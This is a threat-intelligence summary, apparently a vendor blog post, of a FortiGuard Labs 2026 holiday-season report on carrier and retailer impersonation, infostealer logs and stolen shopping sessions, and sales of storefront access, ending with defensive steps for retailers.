-Evidence: first-party · 3 sources · full text
-
-> Attackers Can Target the Real Checkout, Too FortiGuard Labs also found underground listings offering access to existing online stores
-
-A Missed Delivery May Lead to a Fake Payment Page
-
-FortiGuard Labs identified lookalike domains impersonating major carriers, including USPS, UPS, FedEx, and DHL. Fake delivery notices can direct shoppers to pages requesting a small redelivery fee or updated shipping information, enabling operators to collect payments or personal data.
-
-Researchers also documented a fraudulent storefront that copied Walmart’s logo, colors, and product listings to advertise Black Friday deals. A shopper who clicks a link from an ad, search result, or promotional email may encounter familiar branding all the way to checkout. Underground listings for bulk email, caller ID and SMS spoofing, and paid social media engagement show how operators could distribute those links and make fraudulent promotions appear more credible.
-
-Underground Markets Put Stolen Retail Sessions Within Reach
-
-From August through October 2026, FortiGuard Labs collected about 1.72 million infostealer log entries tied to seven major e-commerce platforms. Approximately 1.49 million were associated with Amazon, followed by eBay and AliExpress. The entries came from data that infostealer malware stole from users’ devices.
-
-These logs often contain saved passwords, autofill data, and browser cookies. A valid stolen session cookie can let an attacker access a shopping session that’s already authenticated. Researchers observed a marketplace where buyers could filter listings by website and by whether logs contained cookies, making it easier to find data linked to a specific retailer. Other listings advertised automated tools to check stolen payment cards and services claiming to obtain fraudulent refunds from major retailers.
-
-The report also highlights interest in using AI to make familiar scams more convincing. In one case, a forum user sought a model that could write fluent Romanian and understand local financial practices. This level of localization could make a fraudulent payment request or delivery notice sound more like something a shopper would expect to receive.
-
-Attackers Can Target the Real Checkout, Too
-
-FortiGuard Labs also found underground listings offering access to existing online stores. One seller advertised access to more than 1,000 OpenCart storefronts, claiming buyers could inject JavaScript into them. If the access were genuine, a buyer could use it to install payment-skimming code on legitimate storefronts.
-
-The report also documents confirmed exploitation of vulnerabilities in widely used e-commerce and web platforms. For retailers, this underscores the importance of patching exposed storefronts and monitoring checkout code for changes, especially before transaction volumes increase.
-
-What Retailers Can Do Before Peak Shopping Days
-
-Track retailer and carrier impersonation. Monitor lookalike domains and fraudulent ads, submit confirmed abuse for takedown, and add verified malicious domains to DNS, email, and web filtering controls where appropriate.
-
-Watch for account and payment abuse. Monitor for bursts of failed logins, unusual activity in existing sessions, and clusters of small payment attempts that may indicate card testing. Ensure response teams can quickly revoke compromised sessions.
-
-Protect storefronts and checkout. Prioritize fixes for vulnerabilities under active exploitation, restrict internet-facing administrative access, and alert on unexpected changes to checkout scripts.
-
-Provide customers with a way to verify messages. Retailers should remind shoppers that they can confirm an order or track a package through the retailer’s app, their order history, or the delivery carrier’s official website.
-
-Protect Shoppers from the First Sale Through the Last Return
-
-Holiday fraud can start with a fake promotion and continue through delivery and returns. Ahead of peak shopping days, retailers should verify that their account and checkout protections are working, watch for lookalike sites and fake ads, and monitor dark web marketplaces for stolen customer credentials or offers to access their storefronts. Too often, a shopper reporting a suspicious shipping text to customer support is the first to alert a retailer that someone is impersonating its brand. Customer support, fraud, and security teams must know how to share these reports so they can investigate quickly and take measures while the scam is still active.
-
-Download the FortiGuard Labs Holiday Season Cyber Threats Report 2026 for the full breakdown of malicious domains, examples from underground marketplaces, and the e-commerce vulnerabilities security teams can review before peak shopping days.
 
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
